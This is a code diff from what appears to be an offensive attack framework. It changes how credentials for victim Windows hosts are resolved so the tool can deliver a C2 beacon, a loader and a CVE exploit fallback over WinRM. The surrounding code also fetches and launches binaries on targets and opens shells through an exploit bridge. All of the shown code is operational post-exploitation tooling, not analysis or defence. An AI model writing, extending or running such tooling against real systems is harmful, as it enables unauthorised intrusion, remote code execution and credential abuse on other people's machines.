@@ -783,7 +783,7 @@ def _handoff_worker(
             from modules.atomic_exploit_bridge import open_shell
 
             payload = _load_payload() or {}
-            if _target_os_is_windows(target, sessions_dir) and all(_handoff_credentials(payload)):
+            if _target_os_is_windows(target, sessions_dir) and all(_resolve_handoff_credentials(payload, target, sessions_dir)):
                 if not _ensure_c2_for_handoff(payload, tlog):
                     fail("C2 is not reachable; cannot deploy a beacon")
                     return
@@ -950,17 +950,33 @@ def _target_os_is_windows(target: str, sessions_dir: Path | None = None) -> bool
         return False
 
 
-def _handoff_credentials(payload: dict) -> tuple[str, str]:
+def _handoff_credentials(payload: dict, target: str = "", sessions_dir: Path | None = None) -> tuple[str, str]:
     """Resolve working credentials for the WinRM delivery channel.
 
     Args:
         payload: Loaded payload mapping (sealed values allowed).
+        target: Victim host whose credentials are resolved.
+        sessions_dir: Sessions directory holding the world model.
 
     Returns:
         ``(user, password)`` or empty strings when unavailable. A sealed
         value that cannot be decrypted never degrades into the ciphertext:
         the channel falls back to operator guidance instead.
     """
+    host = str(target or payload.get("rhost", "") or payload.get("target", "") or "").strip()
+    try:
+        from core.credential_source import preferred_pair
+
+        user, password = preferred_pair(
+            host,
+            payload=payload,
+            sessions_dir=sessions_dir,
+            purpose="winrm",
+        )
+        if user and password:
+            return user, password
+    except Exception:
+        pass
     user = str(payload.get("start_user", "") or "").strip()
     sealed = str(payload.get("start_pass", "") or "").strip()
     if not user or not sealed or sealed.startswith("CHANGE_ME"):
@@ -975,6 +991,19 @@ def _handoff_credentials(payload: dict) -> tuple[str, str]:
     if not password:
         return "", ""
     return user, password
+
+
+def _resolve_handoff_credentials(
+    payload: dict, target: str = "", sessions_dir: Path | None = None
+) -> tuple[str, str]:
+    """Call the handoff credential seam tolerating legacy one-arg test patches."""
+    try:
+        return _handoff_credentials(payload, target, sessions_dir)
+    except TypeError:
+        try:
+            return _handoff_credentials(payload, target)
+        except TypeError:
+            return _handoff_credentials(payload)
 
 
 @contextlib.contextmanager
@@ -1332,7 +1361,7 @@ def _deploy_windows_loader_winrm(
         False when the channel was unavailable (caller falls back to
         operator guidance).
     """
-    user, password = _handoff_credentials(payload)
+    user, password = _resolve_handoff_credentials(payload, target, sessions_dir)
     if not user or not password:
         tlog(f"[handoff] no working credentials for WinRM delivery to {target}; falling back to guidance")
         return False
@@ -1769,7 +1798,7 @@ def _deploy_windows_cve22077(
     client_id: str = "",
 ) -> bool:
     """Deliver the CVE-2022-22077 PowerShell fallback over WinRM."""
-    user, password = _handoff_credentials(payload)
+    user, password = _resolve_handoff_credentials(payload, target, sessions_dir)
     if not user or not password:
         return False
     if not _run_headless_fallback(f"lazy_addon run {_WINDOWS_CVE_FALLBACK}", _WINDOWS_FALLBACK_TIMEOUT_S, tlog):
@@ -1820,7 +1849,7 @@ def _deploy_windows_beacon_only(
     Returns:
         True when the binary was fetched and launched over WinRM.
     """
-    user, password = _handoff_credentials(payload)
+    user, password = _resolve_handoff_credentials(payload, target, sessions_dir)
     if not user or not password:
         return False
     host, _http_port = _fallback_stage_endpoint(payload, target)
